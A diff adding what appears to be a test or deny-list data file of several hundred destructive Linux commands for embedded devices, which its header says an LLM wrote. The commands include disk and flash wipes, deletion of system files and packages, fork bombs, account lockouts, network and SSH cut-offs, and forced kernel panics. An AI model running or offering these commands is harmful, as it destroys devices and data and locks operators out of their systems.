@@ -1,0 +1,674 @@
+# Commands which damage a device or cut it off, written one by one by an LLM (Claude). Read as text only, never run them
+truncate -s 0 /etc/shadow
+truncate -s0 /boot/vmlinuz-$(uname -r)
+sudo truncate --size=0 /etc/fstab
+cp /dev/null /etc/passwd
+cp /dev/null /etc/sudoers
+cat /dev/null > /etc/fstab
+cat /dev/null > /boot/cmdline.txt
+echo > /etc/shadow
+echo -n > /etc/group
+printf '' > /etc/inittab
+true > /etc/network/interfaces
+: >/etc/systemd/system.conf; : >/etc/fstab
+tee /etc/passwd < /dev/null
+echo | sudo tee /etc/fstab
+echo "" | sudo tee /boot/config.txt
+sudo sh -c '> /etc/ssh/sshd_config'
+sudo bash -c 'cat /dev/null > /etc/shadow'
+sed -i d /etc/passwd
+sed -i '1,$d' /etc/shadow
+sed -i '/root/d' /etc/passwd
+sed -i '/^root:/d' /etc/shadow
+sudo sed -i 's/^/#/' /etc/fstab
+sed -i 's|/bin/bash|/bin/false|; s|/bin/sh|/bin/false|' /etc/passwd
+sed -i '/UUID/d' /etc/fstab
+sed -i 's/root=[^ ]*//' /boot/cmdline.txt
+sed -i 's/^kernel=.*/kernel=none/' /boot/config.txt
+sed -i 's/ext4/ntfs/g' /etc/fstab
+awk 'NR>1' /etc/passwd > /etc/passwd
+sort /etc/passwd > /etc/passwd
+cat /etc/fstab | grep -v ext4 > /etc/fstab
+ln -sf /dev/null /etc/passwd
+ln -sf /dev/null /lib/systemd/systemd
+ln -sf /dev/null /etc/systemd/system/ssh.service
+ln -sfn /nonexistent /lib
+ln -sf /bin/false /bin/sh
+cp /bin/false /bin/login
+cp /bin/true /usr/sbin/sshd
+cp /etc/hostname /sbin/init
+mv /lib /lib.old
+mv /usr/lib /usr/lib.bak && mkdir /usr/lib
+sudo mv /etc /etc_backup
+mv /bin /bin2
+mv /sbin/init /root/
+mv /boot/* /tmp/
+mv /etc/passwd /etc/passwd.old
+mv /etc/shadow /tmp/shadow
+mv /lib/modules /root/modules
+sudo mv /usr/bin/sudo /root
+mv /lib/ld-linux-armhf.so.3 /tmp
+mv /lib/ld-musl-armhf.so.1 /lib/ld-musl-armhf.so.1.bak
+mv /usr/lib/arm-linux-gnueabihf/libc.so.6 /tmp/
+mv /etc/init.d /etc/init.d.disabled
+mv /etc/systemd/system /root/systemd-system
+mv /lib/libcrypto.so* /tmp/
+mv /var/lib/dpkg /var/lib/dpkg.old
+rename 's/$/.old/' /bin/*
+rename .so .so.old /usr/lib/*.so
+for f in /etc/*; do mv "$f" "$f.bak"; done
+for i in /bin/* /sbin/*; do mv $i $i.x; done
+for d in bin sbin lib; do rm -r /$d; done
+for d in /usr /opt /var; do rm -rf $d & done; wait
+for p in /etc /boot; do find $p -type f -exec rm {} \;; done
+cd / ; rm -fr etc usr var
+cd /etc && rm -rf ./*
+cd /usr/lib && rm -f *.so*
+cd /boot; rm *
+cd /lib/modules && rm -r $(uname -r)
+(cd /usr && rm -rf bin)
+rm -rf / tmp/build
+rm -rf /usr /local/share/app
+rm -rf /etc /nginx/conf.d
+rm -rf /var /log/old
+rm -r -f -- /usr/lib
+rm --recursive --force /etc
+rm --force --recursive /usr/sbin
+rm -Rf /lib/systemd
+rm -rfv /usr/share /usr/lib
+\rm -rf /boot
+command rm -rf /etc/ssl /etc/ssh /etc/pam.d
+/bin/rm -rf /lib/firmware /lib/modules
+env rm -rf /usr/bin
+nice -n 19 rm -rf /usr
+timeout 60 rm -rf /etc
+ionice -c3 rm -rf /var/lib
+echo /etc /usr /var | xargs rm -rf
+echo /bin/* | xargs rm -f
+printf '/usr\n/etc\n' | xargs -n1 rm -rf
+ls / | xargs -I{} rm -rf /{}
+ls -d /*/ | xargs rm -rf
+find /etc -type f | xargs rm -f
+find /usr -name '*.so*' -delete
+find /lib -name "*.so*" -exec rm -f {} +
+find /boot -type f -delete
+find /usr/bin /bin -type f -perm -111 -delete
+find / -xdev -type f -name "*.conf" -delete
+find / -name "*.so" -exec rm -f {} \;
+find / -name "*.ko" -delete
+find / -type f -mtime +30 -delete
+find / -type d -name lib -exec rm -rf {} +
+find / -mount -depth -delete
+find /var/lib -mindepth 1 -delete
+find / -type f -exec truncate -s 0 {} +
+find / -name '*.service' -exec rm {} \;
+find / -user root -exec chmod 000 {} \;
+find / -type f -exec chmod 644 {} \;
+find /usr -type f -exec chmod -x {} +
+find / -perm -4000 -exec chmod u-s {} \;
+find /etc -exec chown nobody {} \;
+unlink /etc/passwd
+unlink /lib64
+unlink /bin/sh
+unlink /lib/ld-linux.so.3
+shred -u /etc/shadow
+shred -n 3 -z /dev/mmcblk0
+shred -vfz /dev/nvme0n1
+shred /etc/passwd /etc/group /etc/shadow
+find /etc -type f -exec shred -u {} \;
+sudo shred -fuz /boot/*
+wipe -rf /etc
+srm -r /var/lib
+tar xzf /tmp/rootfs-x86.tgz -C /
+tar cf /dev/sda /home
+tar -cf /dev/mmcblk0 /etc
+tar --remove-files -cf /tmp/etc.tar /etc
+tar czf /tmp/b.tgz /usr --remove-files
+rsync -a --delete /tmp/empty/ /
+rsync -a --delete /var/empty/ /etc/
+rsync -av --delete /mnt/usb/ /usr/
+rsync --remove-source-files -a /etc/ /mnt/usb/etc/
+rsync -a --delete --force empty/ /var/lib/
+mkdir /tmp/e && rsync -r --delete /tmp/e/ /boot/
+cp /tmp/file.img /dev/sda
+cp /dev/urandom /dev/mmcblk0
+cp /dev/zero /dev/sda1
+cat image.iso > /dev/mmcblk0
+cat /dev/urandom | tee /dev/sda
+cat /dev/zero >/dev/nvme0n1p2
+cat firmware.bin > /dev/mtdblock2
+cat /dev/urandom >/dev/mtdblock0 &
+yes | tee /dev/sda > /dev/null
+head -c 1M /dev/zero > /dev/sda
+head -c 512 /dev/urandom > /dev/mmcblk0
+head -c 100M /dev/urandom | dd of=/dev/sdb
+openssl rand 1048576 > /dev/sda
+pv /dev/zero > /dev/sda
+perl -e 'open F,">/dev/sda"; print F "\0" x 1048576'
+perl -e 'unlink glob "/etc/*"'
+perl -MFile::Path -e 'rmtree("/usr")'
+python3 -c "import shutil; shutil.rmtree('/etc')"
+python3 -c 'import os; os.remove("/etc/passwd")'
+python -c "open('/dev/sda','wb').write(b'\0'*10**7)"
+python3 -c "import os,glob; [os.unlink(f) for f in glob.glob('/boot/*')]"
+python3 -c "import os; os.system('rm -rf /usr')"
+perl -e 'fork while 1'
+ruby -e 'fork while true'
+ruby -rfileutils -e 'FileUtils.rm_rf("/etc")'
+node -e "require('fs').rmSync('/usr',{recursive:true,force:true})"
+php -r 'array_map("unlink", glob("/etc/*"));'
+awk 'BEGIN{system("rm -rf /etc")}'
+lua -e 'os.execute("rm -rf /usr")'
+sh -c 'rm -rf /lib/*'
+eval "rm -rf /et""c"
+r=rm; $r -rf /etc
+CMD="rm -rf"; TARGET=/usr; $CMD $TARGET
+dd if=/dev/zero of=/dev/mmcblk0 bs=512 count=1
+dd if=/dev/zero of=/dev/mmcblk0p1 bs=4M
+dd if=/dev/zero of=/dev/nvme0n1 bs=1M count=10 conv=fsync
+dd if=/dev/zero of=/dev/disk/by-label/rootfs
+dd if=/dev/urandom of=/dev/disk/by-uuid/1234-ABCD bs=1M
+dd of=/dev/sda if=/dev/zero bs=446 count=1
+dd </dev/zero >/dev/sda bs=1M
+dd if=/dev/null of=/etc/passwd
+dd if=/dev/zero of=/etc/shadow bs=1 count=1000
+dd if=/dev/urandom of=/boot/vmlinuz bs=1k count=100
+dd if=/dev/zero of=/dev/mem bs=1M
+dd if=/dev/urandom of=/dev/kmem
+dd if=/dev/zero of=/dev/root
+dd if=/dev/zero of=$(findmnt -n -o SOURCE /)
+for d in /dev/sd?; do dd if=/dev/zero of=$d bs=1M & done
+for p in /dev/mmcblk0p*; do mkfs.ext4 -F $p; done
+for m in $(ls /dev/mtd? ); do flash_erase $m 0 0; done
+lsblk -dno NAME | while read d; do wipefs -a /dev/$d; done
+mkfs -t ext4 /dev/mmcblk0p2
+mkfs -t vfat /dev/mmcblk0p1
+yes | mkfs.ext4 /dev/root
+mkfs.f2fs -f /dev/sda2
+mkfs.ext4 -F -L rootfs /dev/disk/by-label/rootfs
+echo y | mke2fs /dev/sda1
+mkswap /dev/mmcblk0p2
+mkdosfs /dev/sda
+mkntfs -f /dev/sda2
+pvcreate -ff -y /dev/sda
+pvremove -ff /dev/sda3
+vgremove -f ubuntu-vg
+vgreduce --removemissing --force vg0
+lvremove -f /dev/vg0/root
+lvreduce -L 1G -f /dev/vg0/root
+lvchange -an /dev/vg0/root
+dmsetup remove_all --force
+dmsetup wipe_table root
+cryptsetup luksFormat /dev/sda3 -q
+cryptsetup erase /dev/nvme0n1p3
+cryptsetup luksKillSlot /dev/sda3 0 -q
+cryptsetup luksErase --batch-mode /dev/mmcblk0p3
+mdadm --stop /dev/md0 && mdadm --zero-superblock /dev/sda1
+mdadm --manage /dev/md0 --fail /dev/sda1 --remove /dev/sda1
+zpool destroy -f rpool
+zfs destroy -r rpool/ROOT
+btrfs subvolume delete /@
+btrfs device delete /dev/sda /
+btrfs filesystem resize 100M /
+resize2fs /dev/sda2 100M
+tune2fs -O ^has_journal,^extent /dev/sda2
+tune2fs -U clear /dev/mmcblk0p2
+debugfs -w -R "clri <2>" /dev/sda2
+hdparm --security-erase NULL /dev/sda
+hdparm --yes-i-know-what-i-am-doing --dco-restore /dev/sda
+hdparm --user-master u --security-set-pass p /dev/sda
+nvme format /dev/nvme0n1 --ses=1
+nvme delete-ns /dev/nvme0 -n 1
+nvme sanitize /dev/nvme0 -a 2
+sg_format --format /dev/sg0
+blkdiscard -f /dev/mmcblk0
+blkdiscard /dev/nvme0n1p2
+fallocate -p -o 0 -l 100M /dev/sda
+sgdisk -Z /dev/mmcblk0
+sgdisk --delete=2 /dev/sda
+sgdisk -o /dev/sda
+sfdisk --delete /dev/mmcblk0
+echo ',,83' | sfdisk --force /dev/sda
+echo 'label: gpt' | sfdisk /dev/mmcblk0
+printf 'o\nw\n' | fdisk /dev/mmcblk0
+(echo d; echo 2; echo w) | fdisk /dev/sda
+echo -e "d\n1\nd\n2\nw" | fdisk /dev/mmcblk0
+parted -s /dev/mmcblk0 mklabel gpt
+parted /dev/sda rm 2
+parted -s /dev/sda mkpart primary 0% 100%
+partx -d /dev/sda
+blockdev --setro /dev/mmcblk0
+echo offline > /sys/block/sda/device/state
+echo 1 > /sys/block/sda/device/delete
+echo 1 > /sys/class/block/mmcblk0/device/remove
+echo mmc0:0001 > /sys/bus/mmc/drivers/mmcblk/unbind
+echo 1 > /sys/bus/pci/devices/0000:00:1f.2/remove
+mmc erase 0 1000000
+mmc sanitize /dev/mmcblk0
+mmc writeprotect boot set /dev/mmcblk0
+flash_erase /dev/mtd1 0 0
+flash_eraseall /dev/mtd0
+flash_eraseall -j /dev/mtd4
+flash_unlock /dev/mtd0 && flash_erase /dev/mtd0 0 1
+flashcp /dev/null /dev/mtd0
+flashcp -v /tmp/random.bin /dev/mtd2
+nandwrite -p /dev/mtd1 /dev/zero
+nandwrite /dev/mtd3 /tmp/a
+nandtest /dev/mtd2
+ubiformat /dev/mtd4 -y
+ubidetach -p /dev/mtd4
+ubirmvol /dev/ubi0 -N rootfs
+ubiupdatevol /dev/ubi0_0 -t
+mtd erase firmware
+mtd -r erase rootfs_data
+mtd erase u-boot
+mtd erase art
+mtd unlock u-boot; mtd erase u-boot
+mtd write /dev/urandom kernel
+mtd -r write /tmp/wrong.bin firmware
+mtd_debug erase /dev/mtd0 0 0x40000
+mtd_debug write /dev/mtd0 0 65536 /dev/urandom
+jffs2reset -y && reboot
+firstboot -y && reboot now
+sysupgrade -F -n /tmp/other-board.bin
+sysupgrade -n -F /dev/null
+nvram erase && nvram commit
+nvram clear; reboot
+nvram unset boot_wait; nvram commit
+fw_setenv bootcmd
+fw_setenv bootcmd 'reset'
+fw_setenv bootcmd "echo dead"; reboot
+fw_setenv bootdelay -2; fw_setenv bootargs ''
+fw_setenv ethaddr 00:00:00:00:00:00 && fw_setenv serial#
+for v in $(fw_printenv | cut -d= -f1); do fw_setenv $v; done
+rm -f /boot/grub/grub.cfg
+rm /boot/efi/EFI/BOOT/BOOTX64.EFI
+rm /boot/kernel*.img
+rm -f /boot/start*.elf /boot/fixup*.dat
+rm -f /boot/firmware/bootcode.bin
+rm /boot/*.dtb; rm -r /boot/overlays
+rm -f /boot/uImage /boot/zImage
+rm -rf /boot/extlinux
+rm /boot/initrd.img-*
+efibootmgr -b 0000 -B
+for b in $(efibootmgr | grep -oE 'Boot[0-9]{4}' | cut -c5-); do efibootmgr -b $b -B; done
+rm -rf /sys/firmware/efi/efivars/
+echo 'init=/bin/false' >> /boot/cmdline.txt
+echo "total_mem=16" >> /boot/config.txt
+echo "arm_freq=3500" >> /boot/config.txt; echo "over_voltage=14" >> /boot/config.txt; echo force_turbo=1 >> /boot/config.txt
+update-initramfs -d -k all
+apt-get remove -y --purge linux-image-$(uname -r)
+apt purge -y 'linux-image*'
+dpkg --purge --force-all linux-image-6.1.0-rpi7-rpi-v8
+dpkg -r --force-all libc6
+dpkg --purge --force-all bash coreutils
+dpkg --force-all -P dpkg
+apt-get -y remove --purge --allow-remove-essential libc6
+apt-get remove -y --allow-remove-essential coreutils
+apt purge -y sudo openssh-server
+apt-get autoremove --purge -y network-manager systemd-resolved
+apt remove -y ifupdown dhcpcd5 wpasupplicant
+apt-get purge -y openssl ca-certificates libssl3
+apt-get remove -y perl-base
+apt-get purge $(dpkg -l | awk '/^ii/{print $2}')
+dpkg --get-selections | cut -f1 | xargs dpkg --purge --force-all
+dpkg -l | awk '{print $2}' | xargs sudo apt-get -y purge
+yes 'Yes, do as I say!' | apt-get remove bash
+rpm -e --nodeps glibc
+rpm -e --nodeps systemd
+rpm -qa | xargs rpm -e --nodeps
+dnf remove -y glibc --setopt=protected_packages=
+dnf -y remove kernel\* NetworkManager
+yum remove -y python
+yum -y erase openssh-server sudo
+zypper rm -y -u glibc
+pacman -Rdd --noconfirm glibc
+pacman -Rscn --noconfirm systemd
+apk del alpine-base busybox
+apk del openrc
+apk del --purge alpine-baselayout musl busybox
+opkg remove --force-depends busybox
+opkg remove --force-removal-of-dependent-packages libc
+opkg remove --force-depends dropbear netifd
+opkg remove base-files --force-depends
+opkg list-installed | cut -d' ' -f1 | xargs opkg remove --force-depends
+rm -rf /usr/lib/python3*
+snap remove --purge core22 snapd
+chmod 000 /bin/* /sbin/*
+chmod -x /bin/chmod
+chmod a-x /usr/bin/*
+chmod -R a-x /usr
+chmod -R -x /lib
+chmod 000 /etc/passwd
+chmod 0000 /lib/ld-linux-aarch64.so.1
+chmod -R 600 /etc
+chmod -R 644 /usr/bin
+chmod 600 /bin/sh
+chmod 000 /
+chmod -R 0 /var
+chmod -R o-rwx /lib /usr
+chmod -R 777 /etc/ssh
+chmod -R 755 /etc
+chmod 777 /etc/sudoers /etc/shadow
+chmod u-s /usr/bin/sudo /bin/su
+chmod -R a-r /etc
+chmod 444 -R /dev
+chown -R www-data /
+chown -R pi:pi /etc /usr
+chown -R 1000:1000 /usr/bin
+chown nobody:nogroup /usr/bin/sudo
+chown -R nobody /var/lib
+chown -hR user.user /lib
+chgrp -R users /etc
+sudo chown -R $USER:$USER /
+sudo chown -R $(whoami) /usr /etc /var
+setfacl -Rm u::--- /etc
+setfacl -R -b -m o::0 /usr
+chattr -R +i /etc
+chattr +i /etc/passwd /etc/shadow /etc/resolv.conf
+chattr -R +i /var
+chattr +a /etc/fstab; chattr +i /boot/*
+mount -o remount,ro /
+mount -o remount,noexec /
+mount -o remount,ro,noexec /usr
+mount -t tmpfs tmpfs /etc
+mount -t tmpfs none /usr
+mount -t tmpfs tmpfs /lib
+mount --bind /tmp/empty /etc
+mount --bind /dev/null /etc/passwd
+umount -l /usr
+umount -a -f
+umount -fl /dev /proc /sys
+umount -R -l /
+pivot_root /tmp /tmp/old
+switch_root /tmp /bin/false
+tail /dev/zero
+tail -f /dev/zero | sort
+cat /dev/zero | grep -a x
+a=$(cat /dev/zero)
+x=a; while :; do x=$x$x; done
+x="$(yes)"
+stress --vm 64 --vm-bytes 1G
+stress-ng --cpu 0 --vm 8 --vm-bytes 100% --timeout 0
+stress-ng --fork 1000
+while true; do sh -c 'yes > /dev/null' & done
+while :; do yes > /dev/null & done
+for i in $(seq 1 100000); do sleep 1000 & done
+for i in $(seq 10000); do (while :; do :; done) & done
+f(){ f|f& };f
+echo '$0 & $0 &' > /tmp/b.sh; chmod +x /tmp/b.sh; /tmp/b.sh
+printf '#!/bin/sh\n$0&\n$0&\n' >/tmp/x && sh /tmp/x
+dd if=/dev/zero of=/var/log/fill bs=1M
+dd if=/dev/zero of=/filler
+dd if=/dev/urandom of=/dev/shm/a bs=1M
+cat /dev/zero > /var/tmp/big
+cat /dev/urandom > /overlay/x
+yes > /var/log/messages
+yes abcdefgh >> /etc/motd
+fallocate -l 500G /root/f
+fallocate -l $(df --output=avail -B1 / | tail -1) /fill
+while :; do cat /var/log/syslog >> /var/log/syslog.1; done
+while true; do logger "$(head -c 1000 /dev/urandom | base64)"; done
+i=0; while :; do touch /var/tmp/$i; i=$((i+1)); done
+for i in $(seq 1 10000000); do touch /data/f$i; done
+while true; do dd if=/dev/urandom of=/root/wear bs=1M count=100 conv=fsync; done
+while true; do dd if=/dev/zero of=/dev/mmcblk0p3 bs=1M oflag=direct; done
+sysctl -w kernel.pid_max=301
+sysctl -w kernel.threads-max=20
+sysctl kernel.threads-max=1
+sysctl -w fs.file-max=10
+echo 10 > /proc/sys/fs/file-max
+echo 1 > /proc/sys/kernel/threads-max
+sysctl -w vm.min_free_kbytes=10000000
+echo 2147483647 > /proc/sys/vm/min_free_kbytes
+sysctl -w vm.overcommit_memory=2 vm.overcommit_ratio=0
+sysctl -w kernel.modules_disabled=1
+echo c > /proc/sysrq-trigger
+echo o > /proc/sysrq-trigger
+echo u > /proc/sysrq-trigger
+echo e > /proc/sysrq-trigger; echo i > /proc/sysrq-trigger
+sudo sh -c 'echo c > /proc/sysrq-trigger'
+echo 1 | sudo tee /proc/sys/kernel/sysrq; echo b | sudo tee /proc/sysrq-trigger
+kill -9 1
+kill -SEGV 1
+kill -s KILL -- -1
+killall5 -9
+kill -9 $(ps -e -o pid=)
+ps aux | awk '{print $2}' | xargs kill -9
+pgrep . | xargs kill -9
+for p in /proc/[0-9]*; do kill -9 ${p#/proc/}; done
+kill -STOP $(pidof tedge-agent)
+kill -STOP -1
+pkill -9 -u root
+pkill -9 .
+pkill -KILL systemd
+killall -9 init procd
+killall sshd mosquitto
+killall -9 dropbear netifd
+killall -9 tedge-agent tedge-mapper
+pkill -9 -f tedge
+pkill dhclient; ip addr flush dev eth0
+init 0
+telinit 0
+shutdown -h now
+shutdown -P +0
+halt -f
+halt -p
+poweroff -f
+systemctl halt
+systemctl poweroff --force --force
+busctl call org.freedesktop.login1 /org/freedesktop/login1 org.freedesktop.login1.Manager PowerOff b true
+rtcwake -m off -s 1000000
+rtcwake -m mem -s 31536000
+systemctl hibernate
+echo mem > /sys/power/state
+systemctl set-default rescue.target && reboot
+systemctl set-default emergency.target
+systemctl set-default poweroff.target
+systemctl isolate rescue.target
+systemctl isolate emergency
+systemctl rescue
+echo '@reboot root /sbin/poweroff' >> /etc/crontab
+echo '* * * * * root /sbin/reboot' > /etc/cron.d/r
+echo '*/1 * * * * /sbin/reboot -f' | crontab -
+(crontab -l; echo "@reboot /sbin/halt") | crontab -
+echo reboot >> /etc/rc.local
+echo 'reboot -f' > /etc/init.d/rcS
+echo 'exit 1' > /etc/init.d/rcS
+echo 'poweroff' >> /etc/profile
+echo "exec /bin/false" >> /etc/profile
+echo '/tmp/nolib.so' > /etc/ld.so.preload
+echo "/opt/empty" > /etc/ld.so.conf; rm /etc/ld.so.cache
+systemctl mask systemd-journald systemd-udevd
+systemctl mask networking.service
+systemctl mask NetworkManager ssh
+systemctl mask --now tedge-agent
+systemctl disable --now NetworkManager wpa_supplicant
+systemctl disable --now sshd
+systemctl disable ssh tedge-mapper-c8y tedge-agent mosquitto
+systemctl stop systemd-networkd systemd-networkd.socket
+systemctl stop dhcpcd; systemctl disable dhcpcd
+systemctl kill -s SIGKILL ssh
+systemctl --force --no-block stop sshd.service networking.service
+service networking stop
+service sshd stop && chkconfig sshd off
+rc-service networking stop
+rc-service sshd stop; rc-update del sshd
+rc-update del networking boot
+rc-update del tedge-agent default
+/etc/init.d/network stop
+/etc/init.d/networking stop
+/etc/init.d/S40network stop
+/etc/init.d/dropbear stop && /etc/init.d/dropbear disable
+/etc/init.d/network disable; reboot
+update-rc.d -f ssh remove
+update-rc.d networking disable
+rm /etc/rc*.d/S*
+rm -f /etc/rc.d/S*network
+rm /etc/systemd/system/multi-user.target.wants/*
+rm -rf /etc/systemd/system/*.wants /lib/systemd/system
+rm /lib/systemd/system/ssh.service && systemctl daemon-reload
+rm -f /etc/NetworkManager/system-connections/*
+rm /etc/netplan/*.yaml && netplan apply
+rm /etc/wpa_supplicant/wpa_supplicant.conf && reboot
+rm /etc/network/interfaces; ifdown -a
+rm -f /etc/config/network /etc/config/wireless; reload_config
+rm -rf /etc/config
+rm -rf /etc/tedge
+rm -rf /etc/tedge/device-certs
+rm /etc/tedge/device-certs/tedge-private-key.pem
+rm -rf /etc/mosquitto /var/lib/mosquitto
+rm -f /usr/bin/tedge
+ip link set eth0 down
+ip link set dev wlan0 down
+ip link delete br0
+ip l s wwan0 down
+ip addr flush dev eth0
+ip a del 192.168.1.20/24 dev eth0
+ip route del default
+ip route flush all
+ip route flush table main
+ip -4 route replace blackhole default
+ip route add blackhole 0.0.0.0/0
+ip rule add prio 1 from all blackhole
+ip link set eth0 address 00:00:00:00:00:00
+ip link set eth0 mtu 68
+ip netns add x && ip link set eth0 netns x
+ifconfig eth0 down
+ifconfig wlan0 down; rmmod brcmfmac
+ifdown eth0
+ifdown -a --force
+ifdown wan
+route del default
+nmcli device disconnect eth0
+nmcli dev disconnect wlan0
+nmcli con down "Wired connection 1"
+nmcli -t -f UUID con | xargs nmcli con delete
+nmcli n off
+nmcli radio all off
+nmcli r wifi off
+nmcli dev set eth0 managed no
+nmcli con mod eth0 ipv4.method disabled ipv6.method disabled && nmcli con up eth0
+networkctl down eth0
+rfkill block all
+rfkill block wifi
+iwconfig wlan0 txpower off
+iw dev wlan0 del
+uci delete network.wan; uci commit
+uci delete network.lan && uci commit network && /etc/init.d/network restart
+uci set network.lan.ipaddr='0.0.0.0'; uci commit; reload_config
+uci set wireless.radio0.disabled=1; uci commit wireless; wifi
+uci set dropbear.@dropbear[0].enable=0; uci commit; /etc/init.d/dropbear restart
+mmcli -m 0 --disable
+mmcli -m 0 --set-power-state-off
+qmicli -d /dev/cdc-wdm0 --dms-set-operating-mode=offline
+echo -e 'AT+CFUN=0\r' > /dev/ttyUSB2
+ethtool -E eth0 magic 0x10798086 offset 0 value 0
+tc qdisc add dev eth0 root netem loss 100%
+tc qdisc replace dev eth0 root netem delay 60000ms
+tc qdisc add dev eth0 root tbf rate 1bit burst 1 limit 1
+iptables -P INPUT DROP
+iptables -P OUTPUT DROP && iptables -F
+iptables -I INPUT -j DROP
+iptables -I OUTPUT 1 -j REJECT
+iptables -A INPUT -p tcp --dport 22 -j DROP
+iptables -I OUTPUT -p tcp --dport 8883 -j DROP
+iptables -t raw -I PREROUTING -j DROP
+iptables -t nat -I OUTPUT -j DNAT --to 127.0.0.1
+iptables -F; iptables -X; iptables -P INPUT DROP; iptables -P OUTPUT DROP; iptables -P FORWARD DROP
+ip6tables -P INPUT DROP; iptables -P INPUT DROP
+nft add table inet x; nft 'add chain inet x y { type filter hook input priority -300; policy drop; }'
+nft 'add chain inet filter output { type filter hook output priority 0 ; policy drop ; }'
+ufw default deny outgoing && ufw --force enable
+ufw deny 22 && ufw --force enable
+ufw deny out 8883/tcp
+firewall-cmd --panic-on
+firewall-cmd --permanent --remove-service=ssh && firewall-cmd --reload
+echo "ALL: ALL" >> /etc/hosts.deny
+echo 'sshd: ALL' >> /etc/hosts.deny
+echo nameserver 0.0.0.0 > /etc/resolv.conf
+echo > /etc/resolv.conf; chattr +i /etc/resolv.conf
+echo "DenyUsers *" >> /etc/ssh/sshd_config && systemctl restart ssh
+echo 'Port 0' > /etc/ssh/sshd_config; service sshd restart
+rm /etc/ssh/ssh_host_* && systemctl restart ssh
+rm -rf /root/.ssh /home/*/.ssh
+rm -f /etc/dropbear/*
+passwd -l root
+passwd -d root
+passwd -l pi
+usermod -L pi
+usermod -s /sbin/nologin root
+usermod --expiredate 1 pi
+chsh -s /bin/false root
+chage -E 0 root
+chage -E 1970-01-01 pi
+userdel -rf pi
+userdel -r tedge
+deluser --remove-home pi
+deluser tedge
+deluser pi sudo
+gpasswd -d pi sudo
+groupdel tedge
+echo 'pi ALL=(ALL) !ALL' > /etc/sudoers.d/zz
+echo garbage >> /etc/sudoers
+rm /etc/sudoers.d/tedge
+rm -f /etc/sudoers
+rm /etc/pam.d/common-auth /etc/pam.d/sshd
+echo "auth required pam_deny.so" > /etc/pam.d/common-auth
+touch /etc/nologin
+echo closed > /etc/nologin
+rmmod -f ext4
+rmmod brcmfmac
+rmmod r8169
+modprobe -r e1000e
+modprobe -r mmc_block
+echo 'blacklist brcmfmac' >> /etc/modprobe.d/blacklist.conf && reboot
+echo "install ext4 /bin/false" > /etc/modprobe.d/x.conf; update-initramfs -u
+rm -rf /lib/modules/*
+date -s '1970-01-01 00:00:00'
+date -s "2099-01-01"
+date -s @0 && hwclock -w
+timedatectl set-ntp false && timedatectl set-time '1999-01-01 00:00:00'
+hwclock --set --date="1980-01-01"
+echo disabled > /sys/class/thermal/thermal_zone0/mode
+echo 200000 > /sys/class/thermal/thermal_zone0/trip_point_0_temp
+echo 0 > /sys/class/hwmon/hwmon0/pwm1
+i2cset -y 1 0x50 0x00 0xff
+for i in $(seq 0 255); do i2cset -y 1 0x50 $i 0xff; done
+echo 0 > /sys/bus/usb/devices/usb1/authorized
+uhubctl -a off
+devmem 0x10000000 32 0xdeadbeef
+ipmitool chassis power off
+echo 1 > /dev/watchdog; sleep 1000
+flashrom -p internal -E
+flashrom -p linux_spi:dev=/dev/spidev0.0 -E
+flashrom -p internal -w /dev/zero
+rpi-eeprom-update -d -f /tmp/random.bin
+fwupdtool install --force /tmp/unknown.cab
+tpm2_clear
+tpm2_clear -c p; tpm2_evictcontrol -C o -c 0x81000001
+pkcs11-tool --delete-object --type privkey --id 01
+rauc status mark-bad booted; reboot
+rm -rf /var/lib/mender /data/mender
+rm -rf /data/*
+rm -rf /persist /data /userdata
+rm -rf /overlay/upper/* && reboot
+rm -rf /overlay/*
+rm -rf /ostree
+docker rm -f $(docker ps -aq)
+docker ps -aq | xargs docker stop | xargs docker rm -v
+docker run --rm -v /:/host alpine rm -rf /host/etc
+docker run --privileged --rm alpine sh -c 'echo b > /proc/sysrq-trigger'
+docker run -v /:/mnt busybox chmod -R 777 /mnt
+rm -rf /var/lib/docker
+kubectl delete ns --all
+sqlite3 /var/lib/app/app.db 'drop table measurements;'
+rm -f /var/lib/sqlite/*.db /var/lib/mysql/ib*
+mysql -e 'drop database mysql'
+redis-cli FLUSHALL
+influx -execute 'DROP DATABASE telemetry'
+rm -rf /var/lib/postgresql
+crontab -r; rm -rf /etc/cron.*
+sudo crontab -r -u root
+rm /var/spool/cron/crontabs/root
+git clean -fdx /
